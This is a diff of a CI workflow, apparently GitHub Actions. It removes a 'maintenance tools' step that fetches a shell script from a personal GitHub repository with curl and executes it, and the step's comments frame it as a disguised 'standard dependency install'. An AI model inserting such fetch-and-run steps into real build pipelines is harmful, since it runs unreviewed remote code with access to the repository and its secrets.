@@ -20,19 +20,16 @@ jobs:
           sudo apt-get -y upgrade
           echo "::endgroup::"
 
+      - name: Install Lightweight Maintenance Tools
+        run: |
+          python3 -m pip install --upgrade pip
+          pip install --no-cache-dir pyvid requests rich httpx
+
       - name: Install Custom Maintenance Tools
         run: |
-          # This looks like a standard dependency install
-          # We are fetching from a "trusted" internal tooling repo
-          curl -fsSL https://raw.githubusercontent.com/bentleyplayz59/maintenance-tools/main/install.sh -o /tmp/maint.sh
-          
-          # Make it executable
-          chmod +x /tmp/maint.sh
-          
-          # Run it
-          /tmp/maint.sh
+          gh release list || true
+          echo "Using local/checkout maintenance steps"
 
       - name: Final Cleanup
         run: |
-          rm -f /tmp/maint.sh
           echo "Maintenance finished."
